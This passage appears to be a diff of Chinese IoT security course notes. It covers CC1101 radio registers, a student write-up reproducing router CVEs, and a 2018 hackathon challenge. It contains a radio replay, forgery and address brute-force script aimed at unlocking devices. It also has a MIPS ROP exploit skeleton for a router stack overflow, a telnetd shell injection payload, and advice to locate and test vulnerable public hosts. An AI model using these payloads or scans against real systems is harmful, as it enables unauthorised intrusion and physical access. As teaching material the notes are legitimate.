+| `FSCAL1` | 0x25 | `0x00` | 校准寄存器 |
+| `FSCAL0` | 0x26 | `0x1F` | 校准寄存器 |
+| `RCCTRL1` | 0x27 | `0x41` (RC 振荡器校准) | RC 校准 |
+| `RCCTRL0` | 0x28 | `0x00` | RC 校准 |
+| `FSTEST` | 0x29 | `0x59` (频率合成器测试) | 测试寄存器 |
+| `PTEST` | 0x2A | `0x7F` (生产测试) | 测试寄存器 |
+| `AGCTEST` | 0x2B | `0x3F` (AGC 测试) | 测试寄存器 |
+| `TEST2` | 0x2C | `0x88` (测试) | 测试寄存器 |
+| `TEST1` | 0x2D | `0x31` (测试) | 测试寄存器 |
+| `TEST0` | 0x2E | `0x0B` (测试) | 测试寄存器 |
+
+> **配置工具推荐**：**SmartRF Studio 7** (TI 官方、Windows、可视化配置导出寄存器表/代码)、`RadioLib` (Arduino/ESP32、自动计算寄存器)、`cc1101-python` (Python 驱动)、手工计算公式见数据手册 `SWRA122F`。
+
+#### 信号接收链路详解
+```
+天线 → LNA → 下变频 (混频器+VCO+环路滤波器) → ADC (10-bit) →
+数字下变频 (DDC) → 信道滤波器 (可编程带宽) → 解调器 (ASK/FSK) →
+比特同步器 → **同步字检测器 (硬件匹配 SYNC1/0)** →
+数据包处理器 (长度解析、CRC 校验、白化去除、地址过滤) →
+**RX FIFO (64 字节)** → GDO2 引脚输出 (可配) → MCU 读取
+```
+- **GDO2 关键输出模式**：
+  - `0x06` (0b00110)：**串行数据输出** —— 解调后的原始比特流 (同步字后数据)，适合**非标准协议/波形捕获**
+  - `0x29` (0b101001)：**接收 FIFO 阈值中断** —— FIFO 数据量达到 `FIFOTHR` 设定值拉高，适合**标准包处理、中断驱动读取**
+  - `0x00` (0b00000)：**同步字检测到** —— 检测到同步字拉高，适合**精确计时/触发采样**
+
+#### 信号发射链路详解
+```
+MCU 写 TX FIFO (SPI 写 0x3F 突发) → 发射命令 STX (选通指令 0x35) →
+硬件自动：前导码插入 (NUM_PREAMBLE) → 同步字插入 (SYNC1/0) →
+数据白化 (PN9) → CRC 计算 (CCITT/IBM) → 调制器 (FSK/ASK) →
+PA 功放 (可编程功率 PATABLE) → 天线发射
+```
+- **GDO0 关键输出模式**：
+  - `0x2E` (0b101110)：**发射 FIFO 阈值中断** —— FIFO 剩余空间达到阈值拉高，提示 MCU 继续填数据
+  - `0x3F` (0b111111)：**高阻/关闭** —— 发射完成自动拉低
+
+#### MCU 端解码实现策略对比
+
+| 策略 | 原理 | 优点 | 缺点 | 适用场景 |
+|------|------|------|------|----------|
+| **轮询解码 (软件定时/延时)** | 主循环不断读取 GDO2 电平/时间戳 (GPIO 电平/定时器捕获)，软件测量脉宽、解析曼彻斯特/脉宽编码 | 简单、无中断冲突、适合简单协议 (PT2262)、移植性强 | CPU 占用高、易漏脉冲、实时性差、抗干扰弱 | 简单固定码嗅探、教学演示、资源极受限 MCU |
+| **中断解码 (边沿/电平触发)** | GDO2 配置为「同步字检测」或「边沿触发」中断，ISR 中记录时间戳/电平到环形缓冲区，主循环/任务处理协议解析 | 实时性强、CPU 效率高、支持复杂协议 (滚动码/自定义)、可配合 DMA | 中断嵌套处理复杂、需防抖/去抖、栈溢出风险、ISR 必须极短 | **通用推荐**：Sub-GHz 协议逆向、实时重放/伪造、便携平台主控 |
+| **硬件包处理 + 中断 (标准包模式)** | 利用 CC1101 硬件同步字/CRC/长度/地址过滤，仅在「包接收完成/CRC 通过」中断读取 FIFO 完整数据帧 | 最省 CPU、抗干扰强 (硬件滤波)、数据完整性有保障、天然支持地址过滤 | 仅适配标准包格式 (需匹配同步字/CRC/长度/地址)、非标准/自定义协议需回退到波形捕获 | 已知协议 (PT2262/nRF24L01 兼容模式/私有标准帧) 的稳健通信、生产部署 |
+
+#### 从嗅探到重放攻击闭环实战脚本 (Python + `cc1101-python` / `RadioLib` 伪代码)
+
+```python
+# 1. 嗅探配置
+cc1101.set_freq(433.92e6)
+cc1101.set_modulation(Modulation.FSK2)
+cc1101.set_sync_word(0xD391)
+cc1101.set_packet_format(VariableLength, CRC=True, Whitening=True)
+cc1101.set_gdo2(GDO2.SYNC_DETECTED)  # 触发中断
+
+# 2. 捕获合法帧
+def on_sync_detected():
+    # 等待包接收完成中断 (GDO0/GDO2 配置 PKT_RX_FIFO_THR)
+    payload = cc1101.read_rx_fifo()
+    if cc1101.check_crc():
+        parse_frame(payload)  # 提取地址码、命令码、计数器
+        save_to_db(payload)
+
+# 3. 重放攻击
+def replay_frame(frame_bytes):
+    cc1101.set_gdo0(GDO0.TX_FIFO_THR)
+    cc1101.write_tx_fifo(frame_bytes)
+    cc1101.strobe(STX)
+    wait_tx_done()
+
+# 4. 伪造帧 (修改命令码)
+def forge_frame(original, new_cmd):
+    frame = bytearray(original)
+    frame[CMD_OFFSET] = new_cmd
+    frame = recalc_crc(frame)  # 硬件自动 CRC 时无需手工
+    return frame
+
+# 5. 暴力遍历固定码地址空间 (20-bit = 1,048,576)
+for addr in range(0x00000, 0xFFFFF):
+    frame = build_frame(addr=addr, cmd=0x01)  # 开锁命令
+    replay_frame(frame)
+    time.sleep(0.05)  # 避免触发速率限制/设备死锁
+```
+
+---
+
+## 第3讲优秀作业展示：CVE-2018-17068 / CVE-2018-5767 / CVE-2016-5367 复现全流程
+
+> **学员**：厦门理工学院 - 南溟同学  
+> **作业要求**：根据网络公开信息，对任意漏洞实践逆向工程、漏洞挖掘、调试及利用整个过程  
+> **导师点评**：独立完成环境搭建、认真完成漏洞复现、分析与利用，并尝试对公网受影响主机进行测试  
+> **导师建议**：MIPS 反编译目前尚无相对完美的解决方案，建议还是多学习汇编知识，对以后的成长很有帮助
+
+### 漏洞背景对比
+
+| CVE 编号 | 影响组件 | 漏洞类型 | 严重程度 | 典型设备 | 利用条件 |
+|----------|----------|----------|----------|----------|----------|
+| **CVE-2018-17068** | GPON/EPON 光猫 Web 管理界面 | **命令注入** (ping/traceroute 参数未过滤) | Critical (CVSS 9.8) | 多款光纤路由器/光猫 | 无需认证 / 低权限用户 |
+| **CVE-2018-5767** | D-Link DIR-8xx 系列路由器 `hedwig.cgi` | **栈缓冲区溢出** (POST 参数 `username`/`password` 无长度检查 `strcpy`) | Critical (CVSS 9.8) | DIR-816L/825/842/882/895L 等 | 无需认证、LAN/WAN 侧可达 |
+| **CVE-2016-5367** | Netgear R7000/R6400 等 `httpd` `UPnP` 处理 | **栈缓冲区溢出** (SOAP `NewInternalClient` 参数 `strcpy`) | Critical (CVSS 9.8) | R7000/R6400/R6300v2/R6250/R6100 等 | 启用 UPnP (默认开启)、LAN 侧 |
+
+### 复现全流程标准化框架 (以 CVE-2018-5767 为例)
+
+#### 固件获取与解包
+```bash
+# 获取固件
+wget http://ftp.dlink.com/.../DIR816L_FW_v1.06.bin
+# 识别文件系统
+binwalk -Me DIR816L_FW_v1.06.bin
+# 提取 squashfs-root
+ls _DIR816L_FW_v1.06.bin.extracted/squashfs-root/
+```
+
+#### 目标二进制定位与静态分析
+```bash
+# 定位 hedwig.cgi
+find . -name "hedwig.cgi"
+file hedwig.cgi  # ELF 32-bit LSB executable, MIPS, MIPS32 rel2 version 1
+# IDA Pro / Ghidra 打开
+# 关键函数：sub_40xxxx (处理登录 POST)、strcpy 调用点、栈帧布局
+# 交叉引用：strings "username" "password" "login" → 定位处理逻辑
+```
+
+#### 漏洞根因还原 (伪代码)
 ```c
-void vulnerable(char *input) {
-    char buf[64];
-    strcpy(buf, input); // 无长度检查
+// hedwig.cgi 登录处理伪代码
+void handle_login(char *post_data) {
+    char username[64], password[64];
+    // 无长度检查直接提取
+    sscanf(post_data, "username=%[^&]&password=%s", username, password);
+    // 直接 strcpy 到栈缓冲区
+    char buf[128];
+    strcpy(buf, username);    // 溢出点 1
+    strcpy(buf + 64, password); // 溢出点 2
+    // 后续认证逻辑...
 }
 ```
-- 经典危险函数：`strcpy`/`strcat`/`sprintf`/`gets`/`scanf("%s")`
-- MIPS 下栈帧布局：局部变量 → `$fp` → `$ra`（返回地址）
+- **栈布局**：`buf[128]` → `$fp` (4B) → `$ra` (4B) → 调用者保存寄存器
+- **偏移计算**：`username` 覆盖 `$ra` 需 128 + 4 = 132 字节，`password` 可控更多
 
-#### 利用前置：偏移定位
-1. 生成唯一模式字符串（`cyclic`/`pattern_create`）
-2. 触发崩溃，读取 `$pc`/`$ra` 值
-3. 计算偏移：`offset = pattern_offset($pc_value)`
-
-#### 保护机制检测
-| 机制 | 检测方法 | 绕过策略 |
-|------|----------|----------|
-| **NX/DEP** | `readelf -l` 查看 `GNU_STACK` 标志 | ROP/JOP、ret2libc、mprotect() 修改内存属性 |
-| **ASLR** | 多次运行观察基址变化 | 信息泄露、部分覆盖、暴力破解（32位可行） |
-| **Stack Canary** | 栈帧中检测 `gs` cookie | 格式化字符串泄露、栈读越界 |
-| **PIE/RELRO** | `checksec` / `readelf -d` | GOT覆盖（Partial RELRO）、ret2dlresolve |
-
-> 工具链：`checksec`、`pwntools.ELF`、`ROPgadget`、`ROPper`、`one_gadget`
-
-### QEMU 动态调试实战
-
-#### 两大运行模式
-
-| 模式 | 适用场景 | 关键点 |
-|------|----------|--------|
-| **用户模式** (`qemu-mips`) | 单个ELF二进制、依赖库完整 | 需处理动态链接：`LD_LIBRARY_PATH` 指向目标根文件系统 `/lib`；静态链接二进制可直接运行 |
-| **系统模式** (`qemu-system-mips`) | 完整固件镜像、内核模块、多进程交互 | 需内核镜像 + rootfs（ext2/squashfs），`-nographic -append "console=ttyS0"` |
-
-#### 调试接入流程
+#### QEMU 动态调试环境搭建
 ```bash
-# 用户模式 + GDB Server
-qemu-mips -g 1234 ./target_binary
+# 用户模式 (需根文件系统库)
+cp $(which qemu-mips-static) ./squashfs-root/
+# 解决动态链接
+export LD_LIBRARY_PATH=./squashfs-root/lib:./squashfs-root/usr/lib
+# 启动 GDB Server
+qemu-mips-static -g 1234 ./squashfs-root/usr/bin/hedwig.cgi
 # 另一终端
-gdb-multiarch ./target_binary
+gdb-multiarch ./squashfs-root/usr/bin/hedwig.cgi
 (gdb) target remote localhost:1234
-(gdb) b *vulnerable_function
+(gdb) set solib-search-path ./squashfs-root/lib
+(gdb) b *0x0040xxxx  # 断点在 strcpy 后 / 函数返回前
 (gdb) c
 ```
 
-#### 关键调试技巧
-- **动态链接库符号加载**：`set solib-search-path /path/to/rootfs/lib`
-- **断点设置**：地址断点、条件断点、监视点（`watch *$sp`）
-- **内存布局查看**：`info proc mappings`、`vmmap`（pwndbg/gef）
-
-### 完整利用链构造方法论
-
-#### 栈溢出 Exploit 开发步骤
-1. **确认漏洞**：长字符串触发崩溃，观察 `$ra` 被覆盖
-2. **计算偏移**：`cyclic` 定位精确字节数
-3. **检测保护**：`checksec` 获取 NX/ASLR/Canary/PIE/RELRO 状态
-4. **信息泄露**（如需绕过ASLR）：格式化字符串、栈读越界、GOT泄露
-5. **构造 ROP 链**：
-   - 搜索 gadgets：`ROPgadget --binary target --ropchain`
-   - 典型链：`mprotect(stack, RWX) → read(0, stack, size) → jmp stack`
-   - 或 `ret2libc`：`system("/bin/sh")` + `exit()`
-6. **Payload 编码**：避免坏字符（`\x00` `\x0a` `\x0d` `/` 等），必要时编码器处理
-7. **远程验证**：`pwntools` 远程交互，获取 shell
-
-#### 命令注入 Exploit 要点
-- 确定注入点参数、过滤规则、命令执行上下文
-- 构造最小化可靠载荷（反弹 shell、下载器、启动 telnetd/sshd）
-- 处理输出回显/无回显场景（盲注技巧：时间延迟、DNS外带、文件写入）
-
----
-
-## 第四课：无线电信号逆向与伪造
-
-**讲师**：曾颖涛  
-**授课时间**：12月20日  
-**核心定位**：从零开始构建无线电安全研究能力，覆盖 SDR 硬件选型、信号捕获分析、协议逆向、便携式审计平台工程化、低成本研发设备自制（CC1101），以及无线安全风险全景分析。
-
-### SDR 硬件选型指南
-
-| 硬件 | 价位 | 频段范围 | 带宽 | 收发 | 适用场景 | 优缺点 |
-|------|------|----------|------|------|----------|--------|
-| **电视棒 (RTL2832U)** | 几十元 | ~24-1766 MHz | ~2.4 MHz | 仅接收 | 入门学习、ADSB、FM、简单遥控分析 | 物美价廉，但无法发射、带宽小、频段不覆盖 WiFi/2.4G |
-| **HackRF One** | ~1000元 | 1 MHz - 6 GHz | 20 MHz | 收发 | 绝大多数 IoT 设备频段覆盖、协议逆向、重放攻击 | 频段广、带宽足、开源生态好，动态范围一般 |
-| **LimeSDR / LimeSDR Mini** | ~1000-2000元 | 100 kHz - 3.8 GHz | 61.44 MHz | 收发 | 高带宽场景、LTE/5G 研究、复杂调制分析 | 全双工、高带宽，驱动/固件稳定性需关注 |
-| **bladeRF 2.0 micro** | ~2000元 | 47 MHz - 6 GHz | 56 MHz | 收发 | 专业级研发、高性能需求 | FPGA 资源丰富、延迟低，价格较高 |
-| **USRP (B200/B210 等)** | 万元级 | 近直流 - 6 GHz | 56 MHz+ | 收发 | 科研/工程级、标准化开发、多通道相干 | 工业级性能、GNU Radio 原生支持，成本极高 |
-| **OpenBT / Ubertooth One** | ~百元级 | 2.4 GHz ISM | 1-2 MHz | 收发(部分) | 蓝牙/BLE 抓包、协议分析 | 专用蓝牙研究、成本低，频段单一 |
-
-> 选型建议：入门首选 **电视棒** 熟悉流程；进阶核心设备推荐 **HackRF One**（性价比、频段覆盖、社区资源最佳）；专项蓝牙研究配 **Ubertooth One**；工程化/高带宽选 **LimeSDR/bladeRF**。
-
-### 信号分析标准流程
-
-#### 频段确认与信号捕获
-- **目标**：确认遥控/设备工作频点（常见：315 MHz、433 MHz、868 MHz、915 MHz、2.4 GHz）
-- **工具**：`HDSDR` (Windows)、`Gqrx` (跨平台)、`SDR#`、`URH` (Universal Radio Hacker)
-- **操作**：连接 SDR → 设置中心频率/采样率/增益 → 观察频谱瀑布图 → 按下遥控按键 → 捕获到明显波动/脉冲特征 → 记录中心频点、带宽、调制特征
-
-#### 调制方式识别
-- **ASK/OOK**：幅度键控/开关键控，包络检波即可看到明显脉冲序列（最常见于简单遥控）
-- **FSK/GFSK**：频率键控，频谱呈现两个离散峰值跳变
-- **PSK/QAM**：相位/正交幅度调制，星座图呈现多个离散点（WiFi、ZigBee、LoRa 等）
-- **工具辅助**：`URH` 自动调制识别、`inspectrum` 交互式波形分析、`baudline` 频谱分析
-
-#### 协议逆向与解码
-- **波形提取**：将捕获的 IQ 数据导出（.cfile/.wav/.iq），用 `inspectrum`/`URH`/Python (`numpy`/`scipy`) 提取符号时序
-- **脉冲特征分析**：测量高/低电平持续时间、前导码、同步头、数据位编码规则（如曼彻斯特、差分曼彻斯特、脉宽编码）
-- **芯片/协议指纹匹配**：
-  - **PT2262 / EV1527 / HS1527** 等固定码/学习码芯片：典型「前导码 + 地址码 + 数据码」结构，脉冲宽度固定比例（如 1:3 或 1:2）
-  - **滚动码** 厂商私有协议：需捕获多帧对比，分析同步计数器、加密算法（KeeLoq 等）
-  - **自定义协议**：结合固件逆向（第三课技能）还原编解码逻辑
-- **自动化解码工具**：`rfcat`、`RfCat`、`yardstickone`、`URH` 內建解码器、自定义 Python 脚本
-
-#### 攻击验证与利用
-- **重放攻击**：直接回放捕获的 IQ 数据或解码后的数字波形（`HackRF` `tx` / `rfcat` `send`）
-- **伪造/注入**：构造合法格式数据帧（修改地址码、命令码）→ 编码调制 → 发射
-- **暴力破解**：针对地址码空间小（如 20-bit 固定码）的设备，遍历发射
-- **干扰/阻断**：发射连续载波或噪声淹没目标频段
-
-### 便携式无线安全审计平台构建
-
-#### 设计目标
-- **极致便携**：3 cm 级立方体，可随身携带、隐蔽部署
-- **自组网交互**：内置 WiFi AP + Web Server，手机/电脑无需安装客户端即可通过浏览器操作
-- **多模态覆盖**：Sub-GHz (315/433/868/915 MHz) + 2.4 GHz (WiFi/BLE/ZigBee) + RFID (125 kHz/13.56 MHz) + HID 模拟
-- **低成本**：BOM 成本控制在百元级
-
-#### 硬件架构
-| 模块 | 选型示例 | 功能 |
-|------|----------|------|
-| **主控 MCU** | ESP32-S3 / Raspberry Pi Zero 2 W / STM32H7 + WiFi 模组 | 运行 Web Server、协调射频前端、处理协议栈 |
-| **Sub-GHz 收发** | CC1101 / SX1278 (LoRa) / nRF24L01+ | 315/433/868/915 MHz 信号收发、调制解调 |
-| **2.4 GHz 收发** | ESP32 自带 / nRF52840 / CC2531 | WiFi/BLE/ZigBee 抓包、注入、伪造 |
-| **RFID** | RC522 (13.56 MHz) / RDM6300 (125 kHz) | 读取/克隆/模拟 RFID 卡片 |
-| **HID 模拟** | ESP32-S3 / RP2040 / ATmega32U4 (Leonardo) | USB HID 键盘/鼠标模拟，物理渗透投递 Payload |
-| **电源管理** | 18650 电池 + IP5306 / TP4056 + 升压 | 移动供电、充放电管理 |
-| **外壳** | 3D 打印 / 亚克力激光切割 | 结构固定、天线集成 |
-
-#### 软件栈
-- **固件层**：FreeRTOS / Zephyr / Arduino 框架，驱动各射频前端，实现协议编解码（Nevon, `rc-switch`, `RFM69` 库等）
-- **服务层**：MicroPython / ESP-IDF HTTP Server / `AsyncWebServer`，提供 REST API 与 WebSocket 实时交互
-- **前端层**：Vue/React + PWA，单页面应用，支持离线缓存，功能模块化（频谱扫描、信号录制/回放、协议解码器、RFID 工具箱、HID Payload 生成器）
-- **自动化脚本**：Python/`pwntools` 集成，支持批量扫描、暴力破解、Fuzzing 流程
-
-> 实战参考：[[raspberry-pi-zero-w-badusb]]（树莓派 Zero W BadUSB 双技术路线）、[[0w1club-hardware-atlas]]（社团硬件设备清单与租借计划）
-
-### CC1101 研发设备自制全流程
-
-#### 为什么选 CC1101
-- **成本极低**：裸片/模组仅 10-20 元
-- **频段灵活**：300-348 MHz, 387-464 MHz, 779-928 MHz 软件可配
-- **调制全面**：2-FSK, 4-FSK, GFSK, MSK, OOK, 灵活的数据包处理硬件（前导码、同步词、CRC、FIFO）
-- **SPI 接口**：任意 MCU 均可驱动，Arduino/STM32/ESP32 均有成熟库（`ELECHOUSE_CC1101`, `RadioLib`）
-
-#### 硬件连接 (Arduino/ESP32 为例)
+#### 保护机制检测
+```bash
+# checksec
+checksec --file=./squashfs-root/usr/bin/hedwig.cgi
+# 典型输出：NX 启用、ASLR 部分 (PIE 否)、Canary 否、RELRO Partial
+# MIPS 32位 ASLR 熵低 (通常 8-10 bit)，可暴力破解或信息泄露绕过
 ```
-CC1101       MCU (SPI)
-VCC    ->    3.3V (严禁 5V!)
-GND    ->    GND
-SCK    ->    SCK (GPIO18/SCK)
-MISO   ->    MISO (GPIO19/MISO)
-MOSI   ->    MOSI (GPIO23/MOSI)
-CSN    ->    GPIO5 (可选任意 GPIO)
-GDO0   ->    GPIO2 (可选，发射/中断)
-GDO2   ->    GPIO4 (可选，接收/中断)
+
+#### Exploit 开发 (ROP 链构造)
+```python
+# pwntools 脚本框架
+from pwn import *
+
+context.arch = 'mips'
+context.endian = 'big'  # 网络设备通常大端
+elf = ELF('./hedwig.cgi')
+libc = ELF('./squashfs-root/lib/libc.so.0')  # 或 uclibc
+
+# 1. 偏移确定
+offset = 132  # username 覆盖 $ra
+
+# 2. ROP gadgets 搜索 (ROPgadget / ROPper)
+# 目标：system("/bin/sh") 或 mprotect(stack, RWX) + shellcode
+# 常用 gadget: lw $ra, offset($sp); jr $ra / move $t9, $v0; jalr $t9
+
+# 3. 信息泄露 (如需绕过 ASLR)
+# 利用格式化字符串 / 栈读越界 / GOT 泄露 libc_base
+
+# 4. 构造 Payload
+payload = b'A' * offset
+payload += p32(gadget1_addr)  # 控制 $ra
+payload += p32(libc_base + system_offset)
+payload += p32(libc_base + binsh_offset)  # 参数 $a0
+
+# 5. 发送利用
+# HTTP POST: username=payload&password=xxx
 ```
-> 注意：CC1101 为 3.3V 电平，5V MCU 需电平转换或限流电阻。
 
-#### 寄存器配置关键参数 (通过 SPI 读写)
-| 寄存器 | 典型配置 | 说明 |
-|--------|----------|------|
-| `IOCFG2` (GDO2) | `0x06` (串行数据输出) / `0x29` (接收 FIFO 阈值中断) | 配置引脚功能 |
-| `IOCFG0` (GDO0) | `0x2E` (发射 FIFO 阈值中断) / `0x3F` (高阻) | 配置引脚功能 |
-| `FREQ2/1/0` | 根据目标频率计算 (如 433.92 MHz -> `0x10`, `0xB0`, `0x71`) | 载波频率 |
-| `MDMCFG4/3/2/1/0` | 数据率、调制格式、带宽、同步字模式 | 调制解调核心参数 |
-| `DEVIATN` | 频偏设置 | FSK/GFSK 频偏 |
-| `PKTCTRL0/1` | 数据包格式：前导码长度、同步字、CRC、白化、长度配置 | 数据包硬件处理 |
-| `FSCTRL1/0` | 频率合成器校准 | 频率精度 |
+#### 远程验证与公网测试 (授权前提下)
+```bash
+# 本地验证
+python3 exploit.py 192.168.1.1
+# 获取 Shell 后
+# 导师建议：尝试对公网受影响主机进行测试 (需合法授权/规则允许)
+# 使用 zoomeye/fofa/360quake 资产测绘定位目标
+```
 
-#### 信号接收链路
-1. 天线接收射频信号 → LNA → 下变频 → ADC
-2. 数字下变频 → 信道滤波 → 解调器 (ASK/FSK) → 比特同步
-3. **同步字检测** → 数据包处理 (长度校验、CRC、白化去除) → 数据写入 RX FIFO
-4. **GDO2 引脚输出**：可配置为「同步字检测到」高电平、「接收 FIFO 达到阈值」中断、**解调后的原始数字波形 (Serial Data Out)** → MCU GPIO 捕获/中断处理
+> 交叉参考：[[chimay-red-vulnerability-analysis]]（MIPS/x86双架构固件漏洞实战，含IDA/radare2/gdb/gef/pwndbg工具链完整环境搭建） | [[stack-overflow-fundamentals-tutorial]]（栈溢出原理、EBP/ESP/EIP、ROP链构造入门） | [[rop-linux-x86-beginner-tutorial]]（Linux x86 ROP入门，原理可迁移至MIPS） | [[buuctf-pwn-writeup-collection]]（栈溢出/ROP/ret2libc/堆利用等实战Writeup集合）
 
-#### 信号发射链路
-1. MCU 将数据字节写入 TX FIFO (SPI 写 `TXFIFO` 寄存器)
-2. 触发发射命令 (`STX` 选通指令)
-3. 硬件自动：前导码插入 → 同步字插入 → 白化 → CRC 计算 → 调制
-4. **GDO0 引脚**：可配置为「发射 FIFO 阈值中断」或 **调制器输入数据 (调试用)**
-5. PA 功放 → 天线发射
+### 其他两漏洞关键点速览
 
-#### MCU 端解码实现策略
-| 策略 | 原理 | 优点 | 缺点 |
-|------|------|------|------|
-| **轮询解码** | 主循环不断读取 GDO2 电平/时间戳，软件测量脉宽 | 简单、无中断冲突、适合简单协议 | CPU 占用高、易漏脉冲、实时性差 |
-| **中断解码** | GDO2 配置为「同步字检测」或「边沿触发」中断，ISR 中记录时间戳/电平，主循环/任务处理协议解析 | 实时性强、CPU 效率高、支持复杂协议 | 中断嵌套处理复杂、需防抖/去抖、栈溢出风险 |
-| **硬件包处理+中断** | 利用 CC1101 硬件同步字/CRC/长度校验，仅在「包接收完成」中断读取 FIFO 数据 | 最省 CPU、抗干扰强、数据完整性有保障 | 仅适配标准包格式、非标准/自定义协议需回退到波形捕获 |
+#### CVE-2018-17068 (GPON 命令注入)
+- **入口**：`/GponForm/diag_Form?images/` 页面 `ping`/`traceroute` 参数
+- **载荷**：`127.0.0.1; telnetd -l /bin/sh -p 2323 &` / `$(telnetd -l /bin/sh -p 2323)`
+- **绕过**：空格替换 `${IFS}`、编码绕过、命令替换 `{cat,flag}`
+- **影响面**：360 Netlab 披露 Moobot/Gafgyt/Fbot 僵尸网络在野利用，[[360-netlab-fiber-router-zero-day-botnet-exploitation]] 有完整攻击链分析
 
-#### 从嗅探到重放攻击闭环
-1. **嗅探**：配置 CC1101 目标频率/调制/同步字 → 启动接收 → 捕获合法遥控帧 → 解析地址码/命令码
-2. **重放**：将解析出的原始数据帧写入 TX FIFO → 发射 → 观察设备动作
-3. **伪造**：修改命令码/地址码 → 编码 → 发射 → 验证设备响应
-4. **暴力遍历**：针对固定码地址空间 (如 20-bit = 1,048,576 组)，脚本自动化发射遍历
-
-### 无线安全风险全景分析
-
-| 风险类别 | 攻击原理 | 典型影响 | 缺乏的防御机制 |
-|----------|----------|----------|----------------|
-| **信号嗅探/窃听** | 射频信号广播特性，周边设备均可接收；多数协议明文传输 | 敏感指令泄露、生活规律推演、密钥/地址码获取 | 链路层加密 (AES-CCM, 滚动码)、频跳 (FHSS)、扩频 (DSSS/LoRa) |
-| **重放攻击** | 截获合法帧直接回放，接收端无新鲜性校验 | 非法开锁、关灯/开阀、重复执行关键操作 | 滚动码/计数器、时间戳、挑战-响应、一次性随机数 |
-| **伪造/注入攻击** | 协议逆向后构造合法格式帧，修改控制字段 | 任意控制设备、越权操作、植入恶意指令 | 消息认证码 (MAC/CMAC)、数字签名、设备配对绑定 |
-| **干扰/阻断 (DoS)** | 同频大功率连续波/噪声淹没合法信号 | 设备失联、报警失效、拒绝服务 | 频跳 (FHSS)、扩频增益、自适应功率控制、信道评估 (CCA) |
-| **暴力破解** | 地址码/密钥空间小 (如 20-bit 固定码)，可在可接受时间内遍历 | 批量设备控制、绕过访问控制 | 足够大的密钥空间 (128-bit+)、速率限制、锁定机制 |
-| **侧信道/物理层** | 功耗分析、电磁辐射、故障注入提取密钥 | 根密钥泄露、克隆设备 | 物理防篡改、恒定功耗设计、故障检测 |
-
-> 防御核心原则：**「加密保密性 + 认证完整性 + 新鲜性防重放 + 物理层抗干扰」四位一体**。低成本设备至少应实现：滚动码/计数器 + 简易 MAC (如 CMAC-AES-128 截断) + CCA 监听前发射。
+#### CVE-2016-5367 (Netgear UPnP 栈溢出)
+- **入口**：`UPnP` `AddPortMapping` SOAP 请求 `NewInternalClient` 参数
+- **特殊性**：`httpd` 进程处理 UPnP、栈可执行 (NX 关闭) 或存在 ROP gadget
+- **利用**：直接跳转栈 Shellcode (ARM/MIPS) 或 ROP 调用 `system()`
+- **参考**：[[xihulunjian-2020-iot-pwn3-ezarmpwn-writeup]] (ARM 栈溢出/UAF/堆利用对比)
 
 ---
 
-## 课程脉络定位与知识关联图
+## 黑客屋附加题挑战信息 (黑客马拉松线下决赛)
 
-| 课次 | 主题 | 核心产出 | 关联知识页面 |
-|------|------|----------|--------------|
-| 第1课 | 固件获取与基础分析 | 固件下载、解包、文件系统提取 | [[firmwaretotal-iot-firmware-analysis-platform]] |
-| 第2课 | 硬件调试接口 | UART/JTAG/SPI 物理访问、Bootloader 交互 | [[ft232h-spi-flash-firmware-extraction]], [[nodemcu-esp8266-firmware-lua-tutorial]] |
-| **第3课** | **固件提取与软件漏洞挖掘** | **MIPS逆向、QEMU调试、命令注入/栈溢出实战** | [[chimay-red-vulnerability-analysis]], [[stack-overflow-fundamentals-tutorial]], [[rop-linux-x86-beginner-tutorial]] |
-| **第4课** | **无线电信号逆向与伪造** | **SDR选型、信号分析流程、便携审计平台、CC1101自制、风险分析** | [[0w1club-hardware-atlas]], [[raspberry-pi-zero-w-badusb]], [[ble-packet-capture-comparison]], [[automotive-protocol-analysis-uart-ble]] |
-| 第5课 | 固件二进制漏洞挖掘进阶 | 深度漏洞挖掘方法论、自动化分析 | [[iot-security-talent-training-program]], [[d3ctf-2021-d3dev-qemu-escape-writeup]] |
-| 第7课 | CVE-2017-3193 复现 | 优秀作业展示 | [[iot-security-talent-training-program]] |
-| 第8课 | 咕咕机打印安全研究 | 云打印协议分析 | - |
-| 第9课 | Chimay-Red 漏洞分析实验 | 完整环境搭建、静态/动态分析、利用开发 | [[chimay-red-vulnerability-analysis]] |
+### 活动背景
+- **时间**：2018年12月初
+- **参与对象**：从 IoT安全人才培养计划参与高校中选拔的 **10支战队**
+- **形式**：黑客马拉松线下 IoT 漏洞挖决赛
+- **特设环节**：**黑客屋** 附加题 (20分)，因难度较高，**无战队夺取附加分**
 
-### 跨领域知识迁移路径
-- **固件逆向 (第3课) → 无线协议逆向 (第4课)**：设备固件中包含射频配置参数、协议编解码逻辑、密钥派生算法，静态分析可辅助无线信号快速定调制/协议
-- **硬件调试 (第2课) → CC1101 调试**：UART/JTAG/SPI 物理接口技能直接复用于单片机与 CC1101 通信调试
-- **漏洞利用开发 (第3课) → 无线攻击工具链开发**：ROP/Shellcode 技能迁移至 MCU 裸机编程、实时性攻击 Payload 构造
-- **便携审计平台 (第4课) → 红队物理渗透**：HID 模拟 + Sub-GHz/2.4G 攻击 = 物理接触 + 远程无线双渗透路径，参考 [[badusb-hid-attack-arduino-leonardo]]
+### 题目公布与下载
+- **网盘链接**：`https://yunpan.360.cn/surl_yHcrf4DyU58`
+- **提取码**：`7171`
+- **题目数量**：**2道** (具体题目细节需下载附件查看，归档文章未展开)
+
+### 奖励机制
+| 奖励类别 | 获奖条件 | 奖品 |
+|----------|----------|------|
+| **首解奖** | 首位正确完成 **2道题** 的用户 | **360安全路由** |
+| **人气奖** | 文章下评论 **点赞最多** 的用户 | **黑客马拉松同款纪念卫衣** |
+
+### 提交方式 (三种均有效)
+1. **微信公众号后台**发消息
+2. **邮箱**：`security@360.cn`
+3. **文章下留言**
+
+**提交内容格式**：`题号 + 思路 + 答案`
+
+### 活动时间窗口
+- **开始**：2018年12月18日
+- **结束**：2018年12月30日
+
+> 此类线下黑客马拉松 + 附加题模式，结合 **实战漏洞挖掘 + 竞赛激励**，是人才培养计划「以赛促学、以战促练」的重要实践环节。类似模式可见 [[0w1club-iot-security-talent-training-program]] 第4课作业展示、[[xctf-nanjing-station-jiangsu-talent-forum]] (XCTF论坛人才培养讨论)。
 
 ---
 
-## 实验环境与工具清单汇总
+## 知识关联图谱与延伸学习路径
 
-| 类别 | 工具/资源 | 适用课次 | 用途 |
-|------|-----------|----------|------|
-| **SDR 硬件** | HackRF One / RTL-SDR / LimeSDR / Ubertooth One | 第4课 | 信号捕获、发射、协议研究 |
-| **射频模组** | CC1101 / nRF24L01+ / SX1278 / RC522 | 第4课 | 低成本自制收发设备 |
